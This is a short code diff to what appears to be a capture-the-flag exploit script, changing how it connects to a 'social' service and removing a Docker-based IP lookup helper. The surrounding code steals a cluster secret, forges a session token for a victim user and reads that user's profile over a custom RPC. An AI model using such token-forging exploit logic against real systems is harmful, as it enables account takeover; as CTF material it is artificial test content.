@@ -38,12 +38,6 @@ def _rpc(t, sid, op, payload):
     return _recvn(t.sB, n) if n else b""
 
 
-def _svc_ip(version, svc):
-    names = subprocess.check_output(["docker", "ps", "--format", "{{.Names}}"]).decode().split()
-    name = [n for n in names if n.endswith("-v%d-%s-1" % (version, svc))][0]
-    return R.auth_ip(name)          # prefers the *_app network (shared with front)
-
-
 def main():
     flag = "".join(random.choices(string.ascii_uppercase + string.digits, k=31)) + "="
 
@@ -62,7 +56,7 @@ def main():
     print("[*] stolen cluster_secret: %s" % t.secret.decode())
 
     # 3+4) tunnel to SOCIAL, forge session for the victim, read profile
-    t.connect(_svc_ip(1, "social"), 9002)
+    t.connect("social", 9002)
     tok = ("%016x" % uid + "0" * 20).encode()          # forged v1 token
     resp = _rpc(t, 2, 7, struct.pack("<QQ36s", uid, uid, tok))
     about = resp[1:1 + 512].split(b"\x00")[0]
